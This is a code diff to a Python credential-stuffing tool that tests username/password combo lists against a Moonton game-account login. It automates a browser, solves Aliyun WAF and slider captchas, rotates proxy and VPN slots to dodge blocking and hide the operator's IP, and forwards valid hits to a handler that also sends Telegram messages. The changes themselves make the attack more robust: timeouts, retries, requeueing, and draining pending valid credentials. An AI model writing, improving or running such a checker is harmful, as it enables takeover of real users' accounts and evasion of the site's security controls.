@@ -1405,6 +1405,7 @@ async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) 
     while True:
         res_data, u, pw, dec_d = await valid_lookup_q.get()
         tg_msg = None
+        handled = False
         try:
             dec_d = dec_d if isinstance(dec_d, dict) else {}
             guid = dec_d.get('guid', '')
@@ -1418,6 +1419,7 @@ async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) 
                 dbg(f"lookup worker err ({u}): {ex}")
                 info_res = None
             stats['checked'] += 1
+            handled = True
             try:
                 tg_msg = await handle_result('VALID', res_data, u, pw, dec_d, info_res=info_res)
             except Exception as he:
@@ -1432,6 +1434,11 @@ async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) 
                 except Exception as te:
                     dbg(f"lookup send_tg err ({u}): {te}")
         except asyncio.CancelledError:
+            if not handled:
+                try:
+                    valid_lookup_q.put_nowait((res_data, u, pw, dec_d))
+                except Exception:
+                    pass
             raise
         except Exception as ex:
             dbg(f"lookup outer err ({u}): {ex}")
@@ -2529,9 +2536,15 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
 
             if drag_lock is not None:
                 async with drag_lock:
-                    drag_ok = await _do_drag()
+                    try:
+                        drag_ok = await asyncio.wait_for(_do_drag(), timeout=15.0)
+                    except asyncio.TimeoutError:
+                        drag_ok = False
             else:
-                drag_ok = await _do_drag()
+                try:
+                    drag_ok = await asyncio.wait_for(_do_drag(), timeout=15.0)
+                except asyncio.TimeoutError:
+                    drag_ok = False
             if not drag_ok:
                 mult = 0.96
                 continue
@@ -2745,6 +2758,7 @@ def _build_status_snapshot(
             usable_cnt = sum(
                 1 for p_item in live_pool
                 if p_item.get('server', '') not in rot_set
+                and (p_item.get('server', ''), p_item.get('username') or '') not in rot_set
                 and p_item.get('server', '') not in dead_set
                 and (p_item.get('server', ''), p_item.get('username') or '') not in dead_set
             )
@@ -3930,6 +3944,8 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
         '--no-pings',
         '--js-flags=--max-old-space-size=384',
     ]
+    if HEADLESS and os.name != 'nt' and not _PLAT['is_termux_native'] and not _PLAT['is_proot']:
+        _bg_kill_args.extend(['--disable-gpu', '--disable-software-rasterizer'])
     if is_root or _PLAT['is_android'] or _PLAT['is_proot'] or _PLAT['is_termux_native'] or not _PLAT['shm_ok']:
         _bg_kill_args.append('--no-sandbox')
     if PROXY_ENABLED:
@@ -4195,7 +4211,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             }
             return false;
         }"""
-        vue_res = await page.evaluate(_vue_js, [user, passw])
+        vue_res = await asyncio.wait_for(page.evaluate(_vue_js, [user, passw]), timeout=6.0)
         if vue_res == 'CLIENT_INVALID':
             return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
         vue_submitted = (vue_res == 'OK')
@@ -4217,7 +4233,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     except Exception:
                         pass
                     return 'ERR', {'message': 'login_form_not_loaded'}
-            vue_res = await page.evaluate(_vue_js, [user, passw])
+            vue_res = await asyncio.wait_for(page.evaluate(_vue_js, [user, passw]), timeout=6.0)
             if vue_res == 'CLIENT_INVALID':
                 return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
             vue_submitted = (vue_res == 'OK')
@@ -4301,7 +4317,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     try:
                         await page.wait_for_selector(
                             '#aliyunCaptcha-sliding-slider, .btn_slide, [id*="sliding-slider"]',
-                            state='visible', timeout=(8500 if api_result["waf_html"] else 2500)
+                            state='visible', timeout=(8500 if api_result["waf_html"] else 800)
                         )
                     except Exception:
                         pass
@@ -4347,7 +4363,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                         req_sent.clear()
                         did_resubmit = False
                         if vue_submitted:
-                            r2 = await page.evaluate(_vue_js, [user, passw])
+                            r2 = await asyncio.wait_for(page.evaluate(_vue_js, [user, passw]), timeout=6.0)
                             if r2 == 'CLIENT_INVALID':
                                 return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
                             did_resubmit = (r2 == 'OK')
@@ -4519,9 +4535,15 @@ def _gw_api_call_sync(url: str, token: str, method: str, path: str, payload: dic
         parsed = {'ok': 200 <= code < 300, 'data': parsed}
     return int(code), parsed
 
+_GW_API_EXEC = None
+
 async def _gw_api_call(url: str, token: str, method: str, path: str, payload: dict | None = None, timeout_s: float = 45.0) -> tuple[int, dict]:
+    global _GW_API_EXEC
+    if _GW_API_EXEC is None:
+        from concurrent.futures import ThreadPoolExecutor
+        _GW_API_EXEC = ThreadPoolExecutor(max_workers=24, thread_name_prefix="gw_api")
     loop = asyncio.get_running_loop()
-    return await loop.run_in_executor(None, _gw_api_call_sync, url, token, method, path, payload, timeout_s)
+    return await loop.run_in_executor(_GW_API_EXEC, _gw_api_call_sync, url, token, method, path, payload, timeout_s)
 
 def _vpnpool_slot_from_proxy(proxy: dict | None) -> int:
     srv = (proxy or {}).get('server', '')
@@ -4540,17 +4562,19 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
     is_api = bool(api_url and api_lid and (pk in _VPNPOOL_CFG.get('proxy_urls', {})))
     if not (is_local or is_api):
         return
-    if srv in _VPNPOOL_CFG['rotating']:
+    rot_key = pk if is_api else srv
+    if rot_key in _VPNPOOL_CFG['rotating'] or srv in _VPNPOOL_CFG['rotating']:
         return
-    cd_key = slot if is_local else srv
+    cd_key = slot if is_local else pk
     now_t = time.monotonic()
     cd = _VPNPOOL_CFG['cooldown']
     if now_t < cd.get(cd_key, 0.0):
         return
-    _VPNPOOL_CFG['rotating'].add(srv)
+    _VPNPOOL_CFG['rotating'].add(rot_key)
 
     async def _rot_bg():
         ok_rot = False
+        done_cd_key = cd_key
         lk = _VPNPOOL_CFG['lock']
         if lk is None:
             lk = asyncio.Lock()
@@ -4580,6 +4604,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                         new_p = parse_proxy(new_raw)
                         if new_p:
                             new_pk = (new_p.get('server', ''), new_p.get('username') or '')
+                            done_cd_key = new_pk
                             if new_pk != pk:
                                 _VPNPOOL_CFG['proxy_urls'].pop(pk, None)
                                 _PROXY_FAILS[new_pk] = 0
@@ -4602,7 +4627,8 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                         _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}ufasproxy lease dead (404) — stopping workers{W}")
                     elif code == 503:
                         _VPNPOOL_CFG['dead_proxies'].add(pk)
-                        _VPNPOOL_CFG['dead_proxies'].add(srv)
+                        if not usr:
+                            _VPNPOOL_CFG['dead_proxies'].add(srv)
                         _VPNPOOL_CFG['proxy_urls'].pop(pk, None)
                         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} dead (503) — disabled{W}")
                     else:
@@ -4645,7 +4671,8 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
         except Exception as e:
             dbg(f"vpnpool rotate {cd_key} err: {e}")
         finally:
-            cd[cd_key] = time.monotonic() + ((12.0 if ok_rot else 8.0) if is_api else (45.0 if ok_rot else 20.0))
+            cd[done_cd_key] = time.monotonic() + ((12.0 if ok_rot else 8.0) if is_api else (45.0 if ok_rot else 20.0))
+            _VPNPOOL_CFG['rotating'].discard(rot_key)
             _VPNPOOL_CFG['rotating'].discard(srv)
 
     try:
@@ -4653,6 +4680,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
         _VPNPOOL_CFG['tasks'].add(t_bg)
         t_bg.add_done_callback(lambda _t: _VPNPOOL_CFG['tasks'].discard(_t))
     except RuntimeError:
+        _VPNPOOL_CFG['rotating'].discard(rot_key)
         _VPNPOOL_CFG['rotating'].discard(srv)
 _RUN_SALT = f"{os.getpid() % 0xfff:x}{int(time.time()) % 0xffff:x}"
 
@@ -4955,6 +4983,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     async def open_context_and_page(max_attempts: int = 4, rotate_ip: bool = False) -> bool:
         """Open a new context on sticky proxy + navigate to login page."""
         nonlocal worker_epoch, ctx_vpn_epoch, ctx, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv, _last_ctx_err
+        prev_pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '') if cur_proxy_info else None
         if wave_limit and _checked_plus_pending() >= wave_limit:
             return False
         if rotate_ip:
@@ -5041,21 +5070,27 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     ps = p_item.get('server', '')
                     ppk = (ps, p_item.get('username', '') or '')
                     return (ps in _dead_set) or (ppk in _dead_set)
+                def _is_rot(p_item) -> bool:
+                    ps = p_item.get('server', '')
+                    ppk = (ps, p_item.get('username', '') or '')
+                    return (ps in _rot_set) or (ppk in _rot_set)
                 _n_pool = len(pool)
                 _cands = []
                 for _off in range(1, _n_pool + 1):
                     _ci = (pool_idx + _off) % _n_pool
                     cand = pool[_ci]
-                    pk = (cand.get('server', ''), cand.get('username', ''))
-                    if (not _is_dead(cand)) and cand.get('server', '') not in _rot_set and _PROXY_FAILS.get(pk, 0) < 3:
-                        _cands.append((_ci, cand))
+                    pk = (cand.get('server', ''), cand.get('username', '') or '')
+                    if (not _is_dead(cand)) and (not _is_rot(cand)) and _PROXY_FAILS.get(pk, 0) < 3:
+                        _cands.append((_ci, cand, pk))
                 if _cands:
-                    pool_idx, picked = min(_cands, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                    _pref = [x for x in _cands if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands
+                    _sel = min(_pref, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                    pool_idx, picked = _sel[0], _sel[1]
                 if picked is None:
-                    for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
+                    for _pk_clr in [k for k in list(_PROXY_FAILS) if k[0] not in _rot_set and k not in _rot_set and k[0] not in _dead_set and k not in _dead_set]:
                         _PROXY_FAILS.pop(_pk_clr, None)
                     _wait_end = time.monotonic() + 18.0
-                    while time.monotonic() < _wait_end and not _VPNPOOL_CFG.get('api_lease_dead') and all(_is_dead(c) or c.get('server', '') in _rot_set for c in pool):
+                    while time.monotonic() < _wait_end and not _VPNPOOL_CFG.get('api_lease_dead') and all(_is_dead(c) or _is_rot(c) for c in pool):
                         await asyncio.sleep(0.5)
                     if _VPNPOOL_CFG.get('api_lease_dead'):
                         return False
@@ -5063,24 +5098,22 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     for _off in range(1, _n_pool + 1):
                         _ci = (pool_idx + _off) % _n_pool
                         cand = pool[_ci]
-                        if (not _is_dead(cand)) and cand.get('server', '') not in _rot_set:
-                            _cands2.append((_ci, cand))
+                        pk = (cand.get('server', ''), cand.get('username', '') or '')
+                        if (not _is_dead(cand)) and (not _is_rot(cand)):
+                            _cands2.append((_ci, cand, pk))
                     if _cands2:
-                        pool_idx, picked = min(_cands2, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                        _pref2 = [x for x in _cands2 if not (prev_pk and (rotate_ip or attempt > 1) and x[2] == prev_pk)] or _cands2
+                        _sel2 = min(_pref2, key=lambda x: _PROXY_LOAD.get(x[1].get('server', ''), 0))
+                        pool_idx, picked = _sel2[0], _sel2[1]
                 if picked is None:
-                    _alive_cands = [(i_a, c_a) for i_a, c_a in enumerate(pool) if not _is_dead(c_a)]
+                    _alive_cands = [(i_a, c_a) for i_a, c_a in enumerate(pool) if not _is_dead(c_a) and not _is_rot(c_a)]
                     if _VPNPOOL_CFG.get('api_lease_dead') or not _alive_cands:
-                        _last_ctx_err = 'lease_dead' if _VPNPOOL_CFG.get('api_lease_dead') else 'all_proxies_dead'
+                        _last_ctx_err = 'lease_dead' if _VPNPOOL_CFG.get('api_lease_dead') else 'all_proxies_rotating_or_dead'
+                        if attempt < max_attempts and not _VPNPOOL_CFG.get('api_lease_dead') and any(not _is_dead(c_a) for c_a in pool):
+                            await asyncio.sleep(1.5)
+                            continue
                         return False
-                    if attempt < max_attempts:
-                        await asyncio.sleep(1.5)
-                        continue
-                    pool_idx, picked = next(
-                        (((pool_idx + _off) % _n_pool, pool[(pool_idx + _off) % _n_pool])
-                         for _off in range(1, _n_pool + 1)
-                         if not _is_dead(pool[(pool_idx + _off) % _n_pool])),
-                        _alive_cands[0],
-                    )
+                    pool_idx, picked = _alive_cands[0]
                 cur_proxy_info = picked
                 held_proxy_srv = cur_proxy_info.get('server', '') if cur_proxy_info else ''
                 if held_proxy_srv:
@@ -5158,13 +5191,13 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 )
                 stats['proxy_ctx'] += 1
                 ctx_vpn_epoch = vpn_coord.epoch if vpn_coord else 0
-                pages[0] = await ctx.new_page()
+                pages[0] = await asyncio.wait_for(ctx.new_page(), timeout=10.0)
                 await _attach_page(pages[0])
                 _ctx_dt = time.monotonic() - t_ctx0
                 if _ctx_dt >= 4.0:
                     _PERF.record_stall('proxy', _ctx_dt)
                     if cur_proxy_info and _ctx_dt >= 8.0:
-                        pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
+                        pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '')
                         _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
                         if _PROXY_FAILS[pk] >= 3:
                             _maybe_rotate_vpnpool_slot(cur_proxy_info)
@@ -5197,8 +5230,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     finally:
                         if browser_state is not None:
                             browser_state['gate'].set()
-                elif cur_proxy_info:
-                    pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
+                elif cur_proxy_info and not isinstance(e, asyncio.TimeoutError):
+                    pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', '') or '')
                     _PROXY_FAILS[pk] = _PROXY_FAILS.get(pk, 0) + 1
                     if _PROXY_FAILS[pk] >= 3:
                         _maybe_rotate_vpnpool_slot(cur_proxy_info)
@@ -5410,6 +5443,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
             done_item = False
             requeued = False
+            _gen_switches = 0
             try:
                 while True:
                     if vpn_coord is not None:
@@ -5456,7 +5490,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             new_pt = None
                             try:
                                 if ctx is not None and my_gen == ctx_gen:
-                                    new_pt = await ctx.new_page()
+                                    new_pt = await asyncio.wait_for(ctx.new_page(), timeout=10.0)
                                     await _attach_page(new_pt)
                                     if my_gen == ctx_gen and ctx is not None:
                                         pages[tab_idx] = new_pt
@@ -5580,6 +5614,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     if _VPNPOOL_CFG.get('api_lease_dead'):
                         raise RuntimeError("ufasproxy lease expired/closed - stopping worker")
                     if my_gen != ctx_gen or (vpn_coord and (vpn_coord.rotating or vpn_coord.epoch != seen_vpn_ep)):
+                        _gen_switches += 1
+                        if _gen_switches > 6:
+                            combo_q.put_nowait((u, pw))
+                            requeued = True
+                            combo_q.task_done()
+                            done_item = True
+                            await asyncio.sleep(0.2)
+                            break
                         if vpn_coord and not vpn_coord.gate.is_set():
                             try:
                                 await asyncio.wait_for(vpn_coord.gate.wait(), timeout=320.0)
@@ -6400,12 +6442,12 @@ async def async_main():
             assert _parsed_api_p.get('username') == 'u9' and _parsed_api_p.get('password') == 'p9'
             assert (_parsed_api_p['server'], 'u9') in _VPNPOOL_CFG['proxy_urls']
             assert any(f"API slot #{_gw_srv.server_port} rotated" in ln for ln in _LIVE_LOGS)
-            _api_cd_rem = _VPNPOOL_CFG['cooldown'].get(_parsed_api_p['server'], 0.0) - time.monotonic()
+            _api_cd_rem = _VPNPOOL_CFG['cooldown'].get((_parsed_api_p['server'], 'u9'), 0.0) - time.monotonic()
             assert 0.0 < _api_cd_rem <= 15.0, f"API rotate cooldown too long: {_api_cd_rem}"
             _VPNPOOL_CFG['cooldown'].clear()
             # Probe HTTP status parity (405 WAF block must fail just like server.py)
             assert _probe_ok_http_code(200) is True and _probe_ok_http_code(405) is False and _probe_ok_http_code(429) is False
-            # 503 on /rotate retires closed slot permanently from _VPNPOOL_CFG['proxy_urls'] into dead_proxies
+            # 503 on /rotate retires closed slot permanently from _VPNPOOL_CFG['proxy_urls'] into dead_proxies (keyed per pk when username present)
             _dead_raw = d200['proxies'][1]
             _dead_p = parse_proxy(_dead_raw)
             assert _dead_p is not None
@@ -6414,7 +6456,7 @@ async def async_main():
             _maybe_rotate_vpnpool_slot(_dead_p)
             if _VPNPOOL_CFG['tasks']:
                 await asyncio.gather(*list(_VPNPOOL_CFG['tasks']), return_exceptions=True)
-            assert _dead_pk in _VPNPOOL_CFG['dead_proxies'] and _dead_p['server'] in _VPNPOOL_CFG['dead_proxies']
+            assert _dead_pk in _VPNPOOL_CFG['dead_proxies'] and _dead_p['server'] not in _VPNPOOL_CFG['dead_proxies']
             assert _dead_pk not in _VPNPOOL_CFG['proxy_urls']
             # Headroom wait_for_slot exits promptly without sleeping when api_lease_dead is set
             _VPNPOOL_CFG['api_lease_dead'] = True
@@ -6881,8 +6923,10 @@ async def async_main():
     valid_lookup_q = asyncio.Queue()
     lookup_tasks: list[asyncio.Task] = []
     stats['lookup_pending'] = 0
+    _pre_hb_task = None
     _hb_task = None
     _api_hb_task = None
+    _hb_rot_task = None
     activate_cloak_license(args.license_key)
     p_out(f"{c(CYAN)}[*] Preparing browser engine...{W}")
     def _new_bstate():
@@ -6976,6 +7020,11 @@ async def async_main():
             stats['total'] = len(queue)
             stats['status'] = 'STARTING'
             _flush_status_json()
+            async def _pre_hb_loop():
+                while True:
+                    await asyncio.sleep(3.0)
+                    _flush_status_json()
+            _pre_hb_task = asyncio.create_task(_pre_hb_loop())
         if vpn_coord and vpn_coord.ovpn_files:
             if not skip_ovpn_test:
                 good_ovpns = await vpn_coord.probe_ovpns(use_cache=not bool(args.retest_ovpn))
@@ -7167,17 +7216,15 @@ async def async_main():
                 p_out(f"  {c(GRAY)}Execution aborted automatically to protect your real IP.{W}\n")
                 return
             if vpn_api_url and not getattr(args, 'retest_proxies', False):
-                # Quick latency sort (4.5s cap) ranks fastest first while keeping all MT-verified leased proxies
+                # Quick latency sort (4.5s cap) ranks fastest first; only retry slower 8s probe if zero passed <4.5s
                 p_out(f"{c(CYAN)}[*] Ranking {len(raw_p)} gateway proxies by Moonton RTT...{W}")
                 ranked = await test_proxies(raw_p, concurrency=20, timeout_s=4.5, max_ping_ms=4500)
-                seen_rp = {rp for rp, _ in ranked}
-                good_proxies = list(ranked) + [
-                    (rp, parsed_p) for rp in raw_p
-                    if rp not in seen_rp and (parsed_p := parse_proxy(rp))
-                ]
+                if not ranked:
+                    ranked = await test_proxies(raw_p, concurrency=16, timeout_s=8, max_ping_ms=8000)
+                good_proxies = list(ranked)
                 fast_cap = good_proxies[:max(45, NUM_CONTEXTS * 3)] if good_proxies else []
                 if fast_cap:
-                    p_out(f"{c(GREEN)}[*] Using {len(fast_cap)} gateway proxies ({len(ranked)} <4.5s) ✓{W}")
+                    p_out(f"{c(GREEN)}[*] Using {len(fast_cap)} gateway proxies ({len(ranked)} live) ✓{W}")
             else:
                 p_out(f"{c(CYAN)}[*] Testing proxy ping against Moonton API ({len(raw_p)} proxies)...{W}")
                 good_proxies = await test_proxies(raw_p, concurrency=16, timeout_s=(8 if vpn_api_url else 0), max_ping_ms=(8000 if vpn_api_url else 0))
@@ -7217,8 +7264,15 @@ async def async_main():
             render_dashboard(force=True)
         _flush_status_json()
 
+        if _pre_hb_task is not None and not _pre_hb_task.done():
+            _pre_hb_task.cancel()
+        async def _hb_run_vpn_rot(reason_tag: str):
+            try:
+                await vpn_coord.coordinate(reason_tag, vpn_coord.epoch, browser_state, stats)
+            except RuntimeError:
+                pass
         async def _tui_heartbeat():
-            nonlocal _last_heal_info
+            nonlocal _last_heal_info, _hb_rot_task
             while True:
                 await asyncio.sleep(2.0)
                 if _TUI_ACTIVE:
@@ -7233,10 +7287,8 @@ async def async_main():
                     if vpn_coord is not None and not vpn_coord.rotating:
                         _remote_rotate_flag[0] = False
                         if len(vpn_coord.ovpn_files) > 1 or vpn_coord.vpn_cmd:
-                            try:
-                                await vpn_coord.coordinate("remote:rotate", vpn_coord.epoch, browser_state, stats)
-                            except RuntimeError:
-                                pass
+                            if _hb_rot_task is None or _hb_rot_task.done():
+                                _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot("remote:rotate"))
                     elif vpn_coord is None and (_VPNPOOL_CFG.get('api_lease_id') or _VPNPOOL_CFG.get('started')) and live_pool:
                         _remote_rotate_flag[0] = False
                         for _px in list(live_pool):
@@ -7286,10 +7338,8 @@ async def async_main():
                     _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}SMART VPN: {info.get('reason', h_tag)} -> rotating VPN{W}")
                     if not _TUI_ACTIVE:
                         p_out(f"  {c(GOLD)}[SMART] {info.get('reason', h_tag)} -> rotating VPN...{W}")
-                    try:
-                        await vpn_coord.coordinate(f"slow:{h_tag.lower()}", vpn_coord.epoch, browser_state, stats)
-                    except RuntimeError:
-                        pass
+                    if _hb_rot_task is None or _hb_rot_task.done():
+                        _hb_rot_task = asyncio.create_task(_hb_run_vpn_rot(f"slow:{h_tag.lower()}"))
         _hb_task = asyncio.create_task(_tui_heartbeat())
         _lookup_workers_n = min(24, max(8, NUM_CONTEXTS * 2)) if ((INFO_OK and dm) or _induk_lookup_cfg()[0]) else 4
         lookup_tasks = [
@@ -7314,6 +7364,7 @@ async def async_main():
                 return await ensure_browser_slot(b_idx, force_relaunch=force_relaunch, stale_browser=stale_browser)
             while (combo_q.pending > 0) and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                 started_at = time.time()
+                checked_start = _checked_plus_pending()
                 try:
                     cur_b = await _ensure_slot(force_relaunch=(fail_count >= 6 and b_slot['state']['active'] == 0))
                     await run_worker(
@@ -7333,8 +7384,8 @@ async def async_main():
                 except asyncio.CancelledError:
                     raise  # propagate Ctrl+C
                 except Exception as e:
-                    if time.time() - started_at > 60:
-                        fail_count = 0  # reset counter after sustained healthy work
+                    if time.time() - started_at > 60 and _checked_plus_pending() > checked_start:
+                        fail_count = 0  # reset counter only after sustained healthy forward progress
                     fail_count += 1
                     if fail_count > MAX_CONSECUTIVE_FAILS:
                         _PERF.mark_worker_dead(wid)
@@ -7442,7 +7493,7 @@ async def async_main():
     finally:
         # Cancel tasks non-blocking and release gateway lease FIRST (before awaiting joins/browser teardown)
         # so SIGTERM/STOP frees VPN slots immediately instead of losing up to 5s+ and hitting SIGKILL timeout.
-        for _t_bg in (_hb_task, _api_hb_task):
+        for _t_bg in (_pre_hb_task, _hb_task, _api_hb_task, _hb_rot_task):
             if _t_bg is not None and not _t_bg.done():
                 _t_bg.cancel()
         _rot_tasks = list(_VPNPOOL_CFG['tasks'])
@@ -7471,7 +7522,7 @@ async def async_main():
             except BaseException:
                 pass
         tasks = []
-        for _t_bg in (_hb_task, _api_hb_task):
+        for _t_bg in (_pre_hb_task, _hb_task, _api_hb_task, _hb_rot_task):
             if _t_bg is not None:
                 try:
                     await asyncio.wait_for(_t_bg, timeout=1.0)
@@ -7496,6 +7547,18 @@ async def async_main():
             except BaseException:
                 pass
             lookup_tasks = []
+            while not valid_lookup_q.empty():
+                try:
+                    res_data, u, pw, dec_d = valid_lookup_q.get_nowait()
+                except asyncio.QueueEmpty:
+                    break
+                stats['checked'] += 1
+                try:
+                    await handle_result('VALID', res_data, u, pw, dec_d, info_res=None)
+                except Exception:
+                    pass
+                finally:
+                    valid_lookup_q.task_done()
             stats['lookup_pending'] = 0
         if _CACHE_DIRTY:
             _save_static_cache()
